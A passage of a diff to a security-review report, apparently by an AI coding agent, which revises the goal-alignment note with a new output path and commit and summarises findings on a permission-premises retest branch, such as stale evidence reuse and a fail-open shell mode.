this diff. No findings beyond these within the code paths read; endorsement claims pending execution verification.
 
 ## Goal-Alignment Note
 
-Success criterion (verbatim): "a markdown report saved to docs/reviews/security-review-2026-12-15.md in that worktree (with `Commit: 7b23b8c0` at the top), structured per the security-reviewer skill."
-This report is saved at that path with `Commit: 7b23b8c0` below the header, and follows the skill's structure (Trust Boundary Map with sources, anchored findings with Evidence, Untested bypass candidates, Endorsement Claims with `route: code-fact-check`, Primitive sweep, Summary Table, Overall Assessment). It answers the four focus questions: guide rewording (not weakened, Finding 3 for scope), native-coverage overstatement (Findings 2, 3), appendix patterns (Findings 4, 5), conclusions vs. stated limits (Findings 2, 3). Legibility-target: each finding names the doc line a follow-up author would edit.
+Success criterion (verbatim): "a markdown report saved to /tmp/claude-1000/s/793368012320/scratchpad/2026-12-15-permission-premises-retest/review-final/sec/security-review.md (with `Commit: 009ad132` at the top), structured per the security-reviewer skill."
+
+User goal: review branch research/permission-premises-retest before it merges. This review answers the four focus questions. The fixed sections now state native coverage no wider than the probes, except Finding 3, and Findings 4 and 5 at Low. The thing a follow-up would rely on, a fresh re-run, can silently reuse stale evidence (Finding 1). A copier would inherit a fail-open shell mode and an entry point with no canary (Finding 2). The guide wording is safe for a bare-host reader (Endorsement 1). Nothing in the repo was edited or committed, and no process was started.
